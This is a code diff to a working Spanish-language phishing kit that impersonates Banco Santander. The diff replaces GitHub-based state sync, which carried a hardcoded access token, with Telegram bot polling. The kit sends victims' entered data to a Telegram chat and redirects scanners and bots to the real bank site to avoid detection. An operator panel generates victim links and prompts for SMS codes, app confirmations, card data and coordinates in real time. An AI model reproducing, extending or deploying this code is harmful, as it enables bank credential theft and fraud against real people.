@@ -65,51 +65,26 @@ const CFG = {
   CHAT_ID:   "9145539731",
   REDIRECT:  "https://www.bancosantander.es/",
   TELEFONO:  "••• ••• 481",
-  CLOAK:     true,
-  GH_TOKEN:  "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",
-  GH_REPO:   "magdalenafranco197/seguridad",
-  GH_FILE:   "estado.json"
+  CLOAK:     true
 };
 
 const $ = s => document.querySelector(s);
 const P = new URLSearchParams(location.search);
 const ADMIN = P.has("admin");
 const SALA = P.get("s") || "";
-const VIVO = !!SALA && !!CFG.GH_TOKEN;
+const VIVO = !!SALA;
 const ua = navigator.userAgent;
 const esBot = /bot|crawler|spider|headless|urlscan|preview|curl|wget|python|monitor/i.test(ua) || navigator.webdriver;
 if (CFG.CLOAK && !ADMIN && esBot && !P.has("human")) location.replace(CFG.REDIRECT + "?v=" + Date.now());
 
 const VALIDOS = ["otp","app","tarjeta","coord"];
-let pasos = (P.get("p") || "").split(",").map(s => s.trim()).filter(s => VALIDOS.includes(s));
-let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login";
+const TG = m => `https://api.telegram.org/bot${CFG.BOT_TOKEN}/${m}`;
 
 function enviar(txt){
-  const u = `https://api.telegram.org/bot${CFG.BOT_TOKEN}/sendMessage?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
-  new Image().src = u;
-  fetch(u).catch(()=>{});
+  new Image().src = TG("sendMessage") + `?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
 }
 
-const H = () => ({Authorization:"token " + CFG.GH_TOKEN, "Content-Type":"application/json"});
-const api = () => `https://api.github.com/repos/${CFG.GH_REPO}/contents/${CFG.GH_FILE}`;
-
-async function leer(){
-  const r = await fetch(api() + "?t=" + Date.now(), {headers:H(), cache:"no-store"});
-  if(!r.ok) return null;
-  const j = await r.json();
-  return JSON.parse(atob(j.content.replace(/\s/g,"")));
-}
-
-async function escribir(paso){
-  let sha;
-  try{
-    const r = await fetch(api() + "?t=" + Date.now(), {headers:H(), cache:"no-store"});
-    if(r.ok) sha = (await r.json()).sha;
-  }catch(e){}
-  const body = { message:"estado", content: btoa(JSON.stringify({sala:SALA, paso:paso, t:Date.now()})) };
-  if(sha) body.sha = sha;
-  await fetch(api(), {method:"PUT", headers:H(), body: JSON.stringify(body)});
-}
+let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", offset = 0;
 
 function hoy(){
   return new Date().toLocaleDateString("es-ES",{day:"2-digit",month:"long"}) + ", " +
@@ -189,8 +164,7 @@ function seguir(){
     $("#capaTxt").textContent = "Verificando…";
     $("#capa").style.display = "flex";
   } else {
-    if(!pasos.length || idx >= pasos.length - 1){ final(); }
-    else { idx++; pintar(pasos[idx]); }
+    final();
   }
 }
 
@@ -206,16 +180,37 @@ function final(){
   setTimeout(() => location.href = CFG.REDIRECT, 2500);
 }
 
+async function drain(){
+  try{
+    const r = await fetch(TG("getUpdates") + "?timeout=0&limit=50");
+    const j = await r.json();
+    if(j.ok && j.result.length) offset = j.result[j.result.length - 1].update_id + 1;
+  }catch(e){}
+}
+
 async function poll(){
   if(!VIVO || !esperando) return;
-  let e; try{ e = await leer(); }catch(x){ return; }
-  if(!e || e.sala !== SALA) return;
-  if(e.paso === ultimo) return;
-  ultimo = e.paso;
-  esperando = false;
-  $("#capa").style.display = "none";
-  if(e.paso === "final") return final();
-  pintar(e.paso);
+  let j;
+  try{
+    const r = await fetch(TG("getUpdates") + `?offset=${offset}&timeout=0&limit=20`);
+    j = await r.json();
+  }catch(e){ return; }
+  if(!j.ok) return;
+  for(const u of j.result){
+    offset = u.update_id + 1;
+    const t = (u.message && u.message.text) || "";
+    if(!t.startsWith("PASO:")) continue;
+    const p = t.split(":");
+    if(p[1] !== SALA) continue;
+    const paso = p[2];
+    if(paso !== "final" && !VALIDOS.includes(paso)) continue;
+    if(paso === ultimo) continue;
+    ultimo = paso;
+    esperando = false;
+    $("#capa").style.display = "none";
+    if(paso === "final") return final();
+    return pintar(paso);
+  }
 }
 setInterval(poll, 2000);
 
@@ -229,10 +224,9 @@ function copiar(){
     .catch(()=>{});
 }
 
-async function mandar(p){
-  $("#est").textContent = "enviando…";
-  try{ await escribir(p); $("#est").textContent = p; }
-  catch(e){ $("#est").textContent = "error"; }
+function mandar(p){
+  enviar(`PASO:${SALA}:${p}`);
+  $("#est").textContent = p;
 }
 
 function panel(){
@@ -244,7 +238,7 @@ function panel(){
     <label>Enlace para la víctima</label>
     <div class="caja" id="salida">${base()}?s=${s}</div>
     <button id="copiar" onclick="copiar()">Copiar enlace</button>
-    <p class="estado">Paso actual: <b id="est">—</b></p>
+    <p class="estado">Último enviado: <b id="est">—</b></p>
     <div class="chips">
       <button class="chip" onclick="mandar('otp')">Código SMS</button>
       <button class="chip" onclick="mandar('app')">Confirmar en app</button>
@@ -253,13 +247,7 @@ function panel(){
       <button class="chip rojo" onclick="mandar('final')">Finalizar</button>
       <button class="chip" onclick="location.href='${base()}?admin&s='+salaNueva()">Nueva sala</button>
     </div>
-    <a class="enlace" target="_blank" href="${base()}?s=${s}&human">Abrir como víctima (prueba)</a>
-    ${CFG.GH_TOKEN ? "" : '<p class="ultimo" style="color:#c00">Falta GH_TOKEN: sin token no funciona el modo en vivo.</p>'}`;
-  const e2 = setInterval(async () => {
-    let e; try{ e = await leer(); }catch(x){ return; }
-    if(e && e.sala === s) $("#est").textContent = e.paso;
-  }, 3000);
-  window.addEventListener("beforeunload", () => clearInterval(e2));
+    <a class="enlace" target="_blank" href="${base()}?s=${s}&human">Abrir como víctima (prueba)</a>`;
 }
 
 document.addEventListener("input", e => {
@@ -273,7 +261,7 @@ document.addEventListener("input", e => {
   }
 });
 
-if(ADMIN){ panel(); } else { pintar("login"); }
+if(ADMIN){ panel(); } else { drain(); pintar("login"); }
 </script>
 </body>
 </html>
